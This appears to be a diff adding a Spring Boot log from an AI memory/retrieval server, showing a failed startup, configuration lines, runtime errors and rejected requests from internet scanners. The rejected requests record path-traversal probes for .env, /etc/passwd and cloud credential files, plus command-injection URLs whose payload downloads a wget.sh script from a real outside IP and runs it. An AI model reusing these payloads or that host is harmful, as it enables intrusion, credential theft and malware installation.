@@ -1,0 +1,374 @@
+WARNING: Using incubator modules: jdk.incubator.vector
+
+  .   ____          _            __ _ _
+ /\\ / ___'_ __ _ _(_)_ __  __ _ \ \ \ \
+( ( )\___ | '_ | '_| | '_ \/ _` | \ \ \ \
+ \\/  ___)| |_)| | | | | || (_| |  ) ) ) )
+  '  |____| .__|_| |_|_| |_\__, | / / / /
+ =========|_|==============|___/=/_/_/_/
+
+ :: Spring Boot ::                (v4.1.0)
+
+2026-09-13T03:47:10.841Z  INFO 19708 --- [memory-server] [           main] c.i.m.server.MemoryServerApplication     : Starting MemoryServerApplication v0.0.1-SNAPSHOT using Java 25.0.4 with PID 19708 (/root/memory-server.jar started by root in /root)
+2026-09-13T03:47:10.845Z  INFO 19708 --- [memory-server] [           main] c.i.m.server.MemoryServerApplication     : No active profile set, falling back to 1 default profile: "default"
+2026-09-13T03:47:11.776Z  INFO 19708 --- [memory-server] [           main] o.s.boot.tomcat.TomcatWebServer          : Tomcat initialized with port 8080 (http)
+2026-09-13T03:47:11.788Z  INFO 19708 --- [memory-server] [           main] o.apache.catalina.core.StandardService   : Starting service [Tomcat]
+2026-09-13T03:47:11.788Z  INFO 19708 --- [memory-server] [           main] o.apache.catalina.core.StandardEngine    : Starting Servlet engine: [Apache Tomcat/11.0.22]
+2026-09-13T03:47:11.810Z  INFO 19708 --- [memory-server] [           main] b.w.c.s.WebApplicationContextInitializer : Root WebApplicationContext: initialization completed in 908 ms
+2026-09-13T03:47:11.936Z  INFO 19708 --- [memory-server] [           main] org.modeljars.ModelJarInstaller          : Verifying cached model ggml_org_embeddinggemma_300m_gguf_q8_0 (318.1 MiB) at /root/.modeljars/cache/sha256/b5/b5ce9d77a3fc4b3b39ccb5643c36777911cc4eb46a66962eadfa3f5f60490d63/model.gguf
+2026-09-13T03:47:12.228Z  INFO 19708 --- [memory-server] [           main] org.modeljars.ModelJarInstaller          : Model cache verified: ggml_org_embeddinggemma_300m_gguf_q8_0
+2026-09-13T03:47:12.277Z  INFO 19708 --- [memory-server] [           main] c.i.v.c.PanamaVectorUtilSupportProvider  : vectors-core: Using Panama Vector API SIMD provider (vector bits: 256)
+2026-09-13T03:47:12.278Z  INFO 19708 --- [memory-server] [           main] c.i.vectors.core.VectorizationProvider   : vectors-core: provider=PanamaVectorUtilSupport panama=true maxBits=256 preferredBits=256 fastVectorFMA=true fastScalarFMA=true sve=false ggufParallel=true ggufParallelThreshold=1048576 ggufExecutor=persistent ggufThreads=4 ggufChunksPerThread=2 mappedKQuantLongOffsets=auto(q4=true,q5=false,q6=false) q4ShortPairwiseSupported=true q4UnsignedPairwiseSupported=true toggles=[vectors.gguf.threads=4]
+2026-09-13T03:47:12.581Z  INFO 19708 --- [memory-server] [           main] org.modeljars.ModelJarInstaller          : Verifying cached model ggml_org_embeddinggemma_300m_gguf_q8_0 (318.1 MiB) at /root/.modeljars/cache/sha256/b5/b5ce9d77a3fc4b3b39ccb5643c36777911cc4eb46a66962eadfa3f5f60490d63/model.gguf
+2026-09-13T03:47:12.862Z  INFO 19708 --- [memory-server] [           main] org.modeljars.ModelJarInstaller          : Model cache verified: ggml_org_embeddinggemma_300m_gguf_q8_0
+2026-09-13T03:47:12.985Z  INFO 19708 --- [memory-server] [           main] org.modeljars.ModelJarInstaller          : Verifying cached model ggml_org_embeddinggemma_300m_gguf_q8_0 (318.1 MiB) at /root/.modeljars/cache/sha256/b5/b5ce9d77a3fc4b3b39ccb5643c36777911cc4eb46a66962eadfa3f5f60490d63/model.gguf
+2026-09-13T03:47:13.262Z  INFO 19708 --- [memory-server] [           main] org.modeljars.ModelJarInstaller          : Model cache verified: ggml_org_embeddinggemma_300m_gguf_q8_0
+2026-09-13T03:47:13.413Z  INFO 19708 --- [memory-server] [           main] org.modeljars.ModelJarInstaller          : Verifying cached model ggml_org_embeddinggemma_300m_gguf_q8_0 (318.1 MiB) at /root/.modeljars/cache/sha256/b5/b5ce9d77a3fc4b3b39ccb5643c36777911cc4eb46a66962eadfa3f5f60490d63/model.gguf
+2026-09-13T03:47:13.692Z  INFO 19708 --- [memory-server] [           main] org.modeljars.ModelJarInstaller          : Model cache verified: ggml_org_embeddinggemma_300m_gguf_q8_0
+[memory-server] embedder tier: gemma x4 pooled (org.modeljars.huggingface:ggml-org.embeddinggemma-300m-gguf.q8_0:3.0.0-q8_0.1)
+[memory-server] retrieval: hybrid floor=0.00 overFetch=4 rrfK=1 recency=w=0.80 diversity=off graphHops=3 narrated
+[memory-server] admission: supersession OFF — claims accumulate; this is the atomise-without-adjudicate arm, not a deployable configuration
+[memory-server] persistence: OFF (in-memory; restarts lose everything)
+[memory-server] index: vectors dim=768 storage=in-memory
+[memory-server] CONFIG hybrid floor=0.00 overFetch=4 rrfK=1 recency=w=0.80 diversity=off graphHops=3 narrated rerank=off persistence=off index=vectors
+[memory-server] erasure: endpoint=disabled, authority=none (deny)
+[memory-server] trust: uniform (everything REPORTED)
+[memory-server] trunks: strategy=fixed maxHops=3
+[memory-server] fact extraction: ON model=gpt-4o-mini predicates=canon+vocabulary vocabulary=none
+2026-09-13T03:47:14.302Z  WARN 19708 --- [memory-server] [           main] ConfigServletWebServerApplicationContext : Exception encountered during context initialization - cancelling refresh attempt: org.springframework.context.ApplicationContextException: Failed to start bean 'webServerStartStop'
+2026-09-13T03:47:14.316Z  INFO 19708 --- [memory-server] [           main] .s.b.a.l.ConditionEvaluationReportLogger : 
+
+Error starting ApplicationContext. To display the condition evaluation report re-run your application with 'debug' enabled.
+2026-09-13T03:47:14.328Z ERROR 19708 --- [memory-server] [           main] o.s.b.d.LoggingFailureAnalysisReporter   : 
+
+***************************
+APPLICATION FAILED TO START
+***************************
+
+Description:
+
+Web server failed to start. Port 8080 was already in use.
+
+Action:
+
+Identify and stop the proc2026-09-13T03:57:37.970Z  WARN 16120 --- [memory-server] [nio-8080-exec-4] c.i.m.server.api.MemoryApiController     : [ignored-field] textWeight/vectorWeight ignored — this engine fuses channels by reciprocal rank, not weighted sum (fusion smoothing is the analogous knob, fixed per server run)
+2026-09-13T04:08:11.055Z  INFO 16120 --- [memory-server] [nio-8080-exec-5] o.apache.coyote.http11.Http11Processor   : Error parsing HTTP request header
+ Note: further occurrences of HTTP request parsing errors will be logged at DEBUG level.
+
+java.lang.IllegalArgumentException: Invalid character found in method name [0x160x030x010x00{0x010x000x00w0x030x030x14g]o0xf60xbaG0x990xd10x820x8bJ0xc7l0x9d0xe3I0x1b0x02}_0xd80xc330x030x810x860xbc0xa80xb1I0xb30x000x000x1a0xc0/0xc0+0xc00x110xc00x070xc00x130xc00x090xc00x140xc00x0a0x000x050x00/0x0050xc00x120x000x0a0x010x000x0040x000x050x000x050x010x000x000x000x000x000x0a0x000x080x000x060x000x170x000x180x000x190x000x0b0x000x020x010x000x000x0d0x000x100x000x0e0x040x010x040x030x020x010x020x030x040x010x050x010x060x010xff0x010x000x010x00...]. HTTP method names must be tokens
+	at org.apache.coyote.http11.Http11InputBuffer.parseRequestLine(Http11InputBuffer.java:391) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.http11.Http11Processor.service(Http11Processor.java:270) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.AbstractProcessorLight.process(AbstractProcessorLight.java:63) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.AbstractProtocol$ConnectionHandler.process(AbstractProtocol.java:1272) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.net.NioEndpoint$SocketProcessor.doRun(NioEndpoint.java:1801) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.net.SocketProcessorBase.run(SocketProcessorBase.java:52) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.ThreadPoolExecutor.runWorker(ThreadPoolExecutor.java:946) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.ThreadPoolExecutor$Worker.run(ThreadPoolExecutor.java:480) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.TaskThread$WrappingRunnable.run(TaskThread.java:57) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at java.base/java.lang.Thread.run(Thread.java:1474) ~[na:na]
+
+2026-09-13T05:40:21.151Z  INFO 16120 --- [memory-server] [nio-8080-exec-1] o.apache.coyote.http11.Http11Processor   : Error parsing HTTP request header
+ Note: further occurrences of HTTP request parsing errors will be logged at DEBUG level.
+
+java.lang.IllegalArgumentException: Invalid character found in method name [0x160x030x010x010x000x010x000x000xfc0x030x030x7f0xf6Q0x8e0x950x0aFo0x1b0xf780xa50x060xc6S0xab0x1aEf0x82eUgx0xf80xcco0xbe0xb00xf3P0x85 ]. HTTP method names must be tokens
+	at org.apache.coyote.http11.Http11InputBuffer.parseRequestLine(Http11InputBuffer.java:391) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.http11.Http11Processor.service(Http11Processor.java:270) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.AbstractProcessorLight.process(AbstractProcessorLight.java:63) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.AbstractProtocol$ConnectionHandler.process(AbstractProtocol.java:1272) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.net.NioEndpoint$SocketProcessor.doRun(NioEndpoint.java:1801) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.net.SocketProcessorBase.run(SocketProcessorBase.java:52) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.ThreadPoolExecutor.runWorker(ThreadPoolExecutor.java:946) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.ThreadPoolExecutor$Worker.run(ThreadPoolExecutor.java:480) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.TaskThread$WrappingRunnable.run(TaskThread.java:57) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at java.base/java.lang.Thread.run(Thread.java:1474) ~[na:na]
+
+2026-09-13T05:42:20.334Z  INFO 16120 --- [memory-server] [nio-8080-exec-6] o.apache.coyote.http11.Http11Processor   : Error parsing HTTP request header
+ Note: further occurrences of HTTP request parsing errors will be logged at DEBUG level.
+
+java.lang.IllegalArgumentException: Invalid character found in method name [0x160x030x010x000xee0x010x000x000xea0x030x03fR$*0xf70xe60x90s|0xc9Jg!0xb70xb50x1e(f0x9eaF0x96]0xa40xf1W0xe00xae0x93E0x18T ]. HTTP method names must be tokens
+	at org.apache.coyote.http11.Http11InputBuffer.parseRequestLine(Http11InputBuffer.java:391) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.http11.Http11Processor.service(Http11Processor.java:270) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.AbstractProcessorLight.process(AbstractProcessorLight.java:63) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.AbstractProtocol$ConnectionHandler.process(AbstractProtocol.java:1272) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.net.NioEndpoint$SocketProcessor.doRun(NioEndpoint.java:1801) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.net.SocketProcessorBase.run(SocketProcessorBase.java:52) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.ThreadPoolExecutor.runWorker(ThreadPoolExecutor.java:946) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.ThreadPoolExecutor$Worker.run(ThreadPoolExecutor.java:480) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.TaskThread$WrappingRunnable.run(TaskThread.java:57) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at java.base/java.lang.Thread.run(Thread.java:1474) ~[na:na]
+
+2026-09-13T06:06:21.415Z  INFO 16120 --- [memory-server] [nio-8080-exec-3] o.apache.coyote.http11.Http11Processor   : Error parsing HTTP request header
+ Note: further occurrences of HTTP request parsing errors will be logged at DEBUG level.
+
+java.lang.IllegalArgumentException: Invalid character found in method name [0x160x030x010x000xee0x010x000x000xea0x030x030x9a0xac0x1a0xd0DD{0x990xd3O0x0b0x8b0xf1a0xb10x1f0xceP0x867|/0xa6+0x05N0xe40x1f?0x0c0x10] ]. HTTP method names must be tokens
+	at org.apache.coyote.http11.Http11InputBuffer.parseRequestLine(Http11InputBuffer.java:391) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.http11.Http11Processor.service(Http11Processor.java:270) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.AbstractProcessorLight.process(AbstractProcessorLight.java:63) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.AbstractProtocol$ConnectionHandler.process(AbstractProtocol.java:1272) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.net.NioEndpoint$SocketProcessor.doRun(NioEndpoint.java:1801) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.net.SocketProcessorBase.run(SocketProcessorBase.java:52) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.ThreadPoolExecutor.runWorker(ThreadPoolExecutor.java:946) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.ThreadPoolExecutor$Worker.run(ThreadPoolExecutor.java:480) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.TaskThread$WrappingRunnable.run(TaskThread.java:57) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at java.base/java.lang.Thread.run(Thread.java:1474) ~[na:na]
+
+2026-09-13T07:29:23.464Z  WARN 16120 --- [memory-server] [nio-8080-exec-4] o.s.w.s.resource.ResourceHandlerUtils    : "Path contains "../" after call to StringUtils#cleanPath: [static../.env]"
+2026-09-13T07:29:23.761Z  WARN 16120 --- [memory-server] [nio-8080-exec-9] o.s.w.s.resource.ResourceHandlerUtils    : "Path contains "../" after call to StringUtils#cleanPath: [media../.env]"
+2026-09-13T07:29:23.778Z  WARN 16120 --- [memory-server] [nio-8080-exec-6] o.s.w.s.resource.ResourceHandlerUtils    : "Path contains "../" after call to StringUtils#cleanPath: [media../etc/passwd]"
+2026-09-13T07:29:23.778Z  WARN 16120 --- [memory-server] [nio-8080-exec-3] o.s.w.s.resource.ResourceHandlerUtils    : "Path contains "../" after call to StringUtils#cleanPath: [static../.aws/credentials]"
+2026-09-13T07:29:23.779Z  WARN 16120 --- [memory-server] [nio-8080-exec-8] o.s.w.s.resource.ResourceHandlerUtils    : "Path contains "../" after call to StringUtils#cleanPath: [static../.azure/credentials]"
+2026-09-13T07:29:23.781Z  WARN 16120 --- [memory-server] [nio-8080-exec-2] o.s.w.s.resource.ResourceHandlerUtils    : "Path contains "../" after call to StringUtils#cleanPath: [static../etc/passwd]"
+2026-09-13T07:29:23.814Z  WARN 16120 --- [memory-server] [io-8080-exec-12] o.s.w.s.resource.ResourceHandlerUtils    : "Path contains "../" after call to StringUtils#cleanPath: [files../etc/passwd]"
+2026-09-13T07:29:23.911Z  WARN 16120 --- [memory-server] [nio-8080-exec-3] o.s.w.s.resource.ResourceHandlerUtils    : "Path contains "../" after call to StringUtils#cleanPath: [@fs/../.env]"
+2026-09-13T07:29:25.028Z  WARN 16120 --- [memory-server] [io-8080-exec-10] o.s.w.s.resource.ResourceHandlerUtils    : "Path contains "../" after call to StringUtils#cleanPath: [_next/static/../.env]"
+2026-09-13T07:29:25.028Z  WARN 16120 --- [memory-server] [io-8080-exec-13] o.s.w.s.resource.ResourceHandlerUtils    : "Path contains "../" after call to StringUtils#cleanPath: [_next/../.env]"
+2026-09-13T07:29:25.029Z  WARN 16120 --- [memory-server] [nio-8080-exec-9] o.s.w.s.resource.ResourceHandlerUtils    : "Path contains "../" after call to StringUtils#cleanPath: [_next/../.aws/credentials]"
+2026-09-13T07:29:25.036Z  WARN 16120 --- [memory-server] [nio-8080-exec-4] o.s.w.s.resource.ResourceHandlerUtils    : "Path contains "../" after call to StringUtils#cleanPath: [_nuxt/../.env]"
+2026-09-13T07:29:25.094Z  WARN 16120 --- [memory-server] [nio-8080-exec-5] o.s.w.s.resource.ResourceHandlerUtils    : "Path contains "../" after call to StringUtils#cleanPath: [files../.env]"
+2026-09-13T07:29:25.097Z  WARN 16120 --- [memory-server] [io-8080-exec-17] o.s.w.s.resource.ResourceHandlerUtils    : "Path contains "../" after call to StringUtils#cleanPath: [static../proc/self/environ]"
+2026-09-13T07:29:25.588Z  WARN 16120 --- [memory-server] [io-8080-exec-13] o.s.w.s.resource.ResourceHandlerUtils    : "Path contains "../" after call to StringUtils#cleanPath: [_next/../.azure/credentials]"
+2026-09-13T07:29:25.588Z  WARN 16120 --- [memory-server] [nio-8080-exec-5] o.s.w.s.resource.ResourceHandlerUtils    : "Path contains "../" after call to StringUtils#cleanPath: [static../.azure/accessTokens.json]"
+2026-09-13T07:29:30.606Z  WARN 16120 --- [memory-server] [nio-8080-exec-7] o.s.w.s.resource.ResourceHandlerUtils    : "Path contains "../" after call to StringUtils#cleanPath: [static/../.env]"
+2026-09-13T07:29:30.606Z  WARN 16120 --- [memory-server] [io-8080-exec-12] o.s.w.s.resource.ResourceHandlerUtils    : "Path contains "../" after call to StringUtils#cleanPath: [static/js/../.env]"
+2026-09-13T07:29:30.616Z  WARN 16120 --- [memory-server] [io-8080-exec-21] o.s.w.s.resource.ResourceHandlerUtils    : "Path contains "../" after call to StringUtils#cleanPath: [static/../.env]"
+2026-09-13T07:51:22.840Z  INFO 16120 --- [memory-server] [io-8080-exec-11] o.apache.coyote.http11.Http11Processor   : Error parsing HTTP request header
+ Note: further occurrences of HTTP request parsing errors will be logged at DEBUG level.
+
+java.lang.IllegalArgumentException: Invalid character found in method name [0x050x010x00...]. HTTP method names must be tokens
+	at org.apache.coyote.http11.Http11InputBuffer.parseRequestLine(Http11InputBuffer.java:391) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.http11.Http11Processor.service(Http11Processor.java:270) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.AbstractProcessorLight.process(AbstractProcessorLight.java:63) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.AbstractProtocol$ConnectionHandler.process(AbstractProtocol.java:1272) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.net.NioEndpoint$SocketProcessor.doRun(NioEndpoint.java:1801) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.net.SocketProcessorBase.run(SocketProcessorBase.java:52) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.ThreadPoolExecutor.runWorker(ThreadPoolExecutor.java:946) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.ThreadPoolExecutor$Worker.run(ThreadPoolExecutor.java:480) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.TaskThread$WrappingRunnable.run(TaskThread.java:57) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at java.base/java.lang.Thread.run(Thread.java:1474) ~[na:na]
+
+2026-09-13T09:14:22.364Z  INFO 16120 --- [memory-server] [io-8080-exec-21] o.apache.coyote.http11.Http11Processor   : Error parsing HTTP request header
+ Note: further occurrences of HTTP request parsing errors will be logged at DEBUG level.
+
+java.lang.IllegalArgumentException: Invalid character found in method name [0x050x010x00...]. HTTP method names must be tokens
+	at org.apache.coyote.http11.Http11InputBuffer.parseRequestLine(Http11InputBuffer.java:391) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.http11.Http11Processor.service(Http11Processor.java:270) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.AbstractProcessorLight.process(AbstractProcessorLight.java:63) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.AbstractProtocol$ConnectionHandler.process(AbstractProtocol.java:1272) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.net.NioEndpoint$SocketProcessor.doRun(NioEndpoint.java:1801) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.net.SocketProcessorBase.run(SocketProcessorBase.java:52) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.ThreadPoolExecutor.runWorker(ThreadPoolExecutor.java:946) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.ThreadPoolExecutor$Worker.run(ThreadPoolExecutor.java:480) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.TaskThread$WrappingRunnable.run(TaskThread.java:57) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at java.base/java.lang.Thread.run(Thread.java:1474) ~[na:na]
+
+2026-09-13T09:57:18.305Z ERROR 16120 --- [memory-server] [io-8080-exec-11] o.a.c.c.C.[.[.[/].[dispatcherServlet]    : Servlet.service() for servlet [dispatcherServlet] in context with path [] threw exception [Request processing failed: java.lang.ArrayIndexOutOfBoundsException: Index 65537 out of bounds for length 65537] with root cause
+
+java.lang.ArrayIndexOutOfBoundsException: Index 65537 out of bounds for length 65537
+	at com.integrallis.models.backend.purejava.ops.TensorOps.tableTanh(TensorOps.java:1605) ~[backend-java-0.3.31.jar!/:na]
+	at com.integrallis.models.backend.purejava.ops.TensorOps.geluGlu(TensorOps.java:1590) ~[backend-java-0.3.31.jar!/:na]
+	at com.integrallis.models.backend.purejava.ops.TensorOps.geluGlu(TensorOps.java:1524) ~[backend-java-0.3.31.jar!/:na]
+	at com.integrallis.models.backend.purejava.llama.EncoderForwardPass.lambda$applyAttentionAndFeedForward$0(EncoderForwardPass.java:503) ~[backend-java-0.3.31.jar!/:na]
+	at com.integrallis.models.backend.purejava.llama.EncoderForwardPass.lambda$forEachPosition$0(EncoderForwardPass.java:223) ~[backend-java-0.3.31.jar!/:na]
+	at java.base/java.lang.VirtualThread.run(VirtualThread.java:460) ~[na:na]
+
+2026-09-13T10:03:55.184Z ERROR 16120 --- [memory-server] [io-8080-exec-14] o.a.c.c.C.[.[.[/].[dispatcherServlet]    : Servlet.service() for servlet [dispatcherServlet] in context with path [] threw exception [Request processing failed: java.lang.ArrayIndexOutOfBoundsException] with root cause
+
+java.lang.ArrayIndexOutOfBoundsException
+
+2026-09-13T16:13:14.231Z  INFO 16120 --- [memory-server] [io-8080-exec-23] o.apache.coyote.http11.Http11Processor   : Error parsing HTTP request header
+ Note: further occurrences of HTTP request parsing errors will be logged at DEBUG level.
+
+java.lang.IllegalArgumentException: Invalid character found in method name [0x160x030x010x050xa80x010x000x050xa40x030x03d0xe40xce$SW0xee0xc70x010x940xc30xe80x030x0f0xael0x0f0x9e%0x8cY0x91J0xa4+t0xb10xa40x830xe80xd50x7f ]. HTTP method names must be tokens
+	at org.apache.coyote.http11.Http11InputBuffer.parseRequestLine(Http11InputBuffer.java:391) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.http11.Http11Processor.service(Http11Processor.java:270) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.AbstractProcessorLight.process(AbstractProcessorLight.java:63) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.AbstractProtocol$ConnectionHandler.process(AbstractProtocol.java:1272) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.net.NioEndpoint$SocketProcessor.doRun(NioEndpoint.java:1801) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.net.SocketProcessorBase.run(SocketProcessorBase.java:52) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.ThreadPoolExecutor.runWorker(ThreadPoolExecutor.java:946) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.ThreadPoolExecutor$Worker.run(ThreadPoolExecutor.java:480) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.TaskThread$WrappingRunnable.run(TaskThread.java:57) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at java.base/java.lang.Thread.run(Thread.java:1474) ~[na:na]
+
+2026-09-13T18:07:45.755Z  INFO 16120 --- [memory-server] [io-8080-exec-21] o.apache.coyote.http11.Http11Processor   : Error parsing HTTP request header
+ Note: further occurrences of HTTP request parsing errors will be logged at DEBUG level.
+
+java.lang.IllegalArgumentException: Invalid character found in the request target [/card_scan.php?No=30&ReaderNo=`cd${IFS}/tmp;rm${IFS}-rf${IFS}wget.sh;wget${IFS}http://120.193.219.210:800/wget.sh;busybox${IFS}wget${IFS}http://120.193.219.210:800/wget.sh;sh${IFS}wget.sh${IFS}nortek;` ]. The valid characters are defined in RFC 7230 and RFC 3986
+	at org.apache.coyote.http11.Http11InputBuffer.parseRequestLine(Http11InputBuffer.java:466) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.http11.Http11Processor.service(Http11Processor.java:270) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.AbstractProcessorLight.process(AbstractProcessorLight.java:63) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.AbstractProtocol$ConnectionHandler.process(AbstractProtocol.java:1272) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.net.NioEndpoint$SocketProcessor.doRun(NioEndpoint.java:1801) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.net.SocketProcessorBase.run(SocketProcessorBase.java:52) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.ThreadPoolExecutor.runWorker(ThreadPoolExecutor.java:946) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.ThreadPoolExecutor$Worker.run(ThreadPoolExecutor.java:480) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.TaskThread$WrappingRunnable.run(TaskThread.java:57) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at java.base/java.lang.Thread.run(Thread.java:1474) ~[na:na]
+
+2026-09-13T18:07:45.763Z  INFO 16120 --- [memory-server] [io-8080-exec-30] o.apache.coyote.http11.Http11Processor   : Error parsing HTTP request header
+ Note: further occurrences of HTTP request parsing errors will be logged at DEBUG level.
+
+java.lang.IllegalArgumentException: Invalid character found in the request target [/cgi/bin;/board.cgi?cmd=`cd${IFS}/tmp;rm${IFS}-rf${IFS}wget.sh;wget${IFS}http://120.193.219.210:800/wget.sh;busybox${IFS}wget${IFS}http://120.193.219.210:800/wget.sh;sh${IFS}wget.sh${IFS}vacron;` ]. The valid characters are defined in RFC 7230 and RFC 3986
+	at org.apache.coyote.http11.Http11InputBuffer.parseRequestLine(Http11InputBuffer.java:466) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.http11.Http11Processor.service(Http11Processor.java:270) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.AbstractProcessorLight.process(AbstractProcessorLight.java:63) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.AbstractProtocol$ConnectionHandler.process(AbstractProtocol.java:1272) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.net.NioEndpoint$SocketProcessor.doRun(NioEndpoint.java:1801) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.net.SocketProcessorBase.run(SocketProcessorBase.java:52) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.ThreadPoolExecutor.runWorker(ThreadPoolExecutor.java:946) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.ThreadPoolExecutor$Worker.run(ThreadPoolExecutor.java:480) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.tomcat.util.threads.TaskThread$WrappingRunnable.run(TaskThread.java:57) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at java.base/java.lang.Thread.run(Thread.java:1474) ~[na:na]
+
+2026-09-13T18:07:45.765Z  INFO 16120 --- [memory-server] [io-8080-exec-25] o.apache.coyote.http11.Http11Processor   : Error parsing HTTP request header
+ Note: further occurrences of HTTP request parsing errors will be logged at DEBUG level.
+
+java.lang.IllegalArgumentException: Invalid character found in the request target [/p_/webdav/xmltools/minidom/xml/sax/saxutils/os/popen2?cmd=cd${IFS}/tmp;rm${IFS}-rf${IFS}wget.sh;wget${IFS}http://120.193.219.210:800/wget.sh;busybox${IFS}wget${IFS}http://120.193.219.210:800/wget.sh;sh${IFS}wget.sh${IFS}plone; ]. The valid characters are defined in RFC 7230 and RFC 3986
+	at org.apache.coyote.http11.Http11InputBuffer.parseRequestLine(Http11InputBuffer.java:466) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.http11.Http11Processor.service(Http11Processor.java:270) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.AbstractProcessorLight.process(AbstractProcessorLight.java:63) ~[tomcat-embed-core-11.0.22.jar!/:na]
+	at org.apache.coyote.AbstractProtocol$ConnectionHandler.process(AbstractProtocol.java:1272) ~[tomcat-embed-core-11.0.22.jar!/:na]
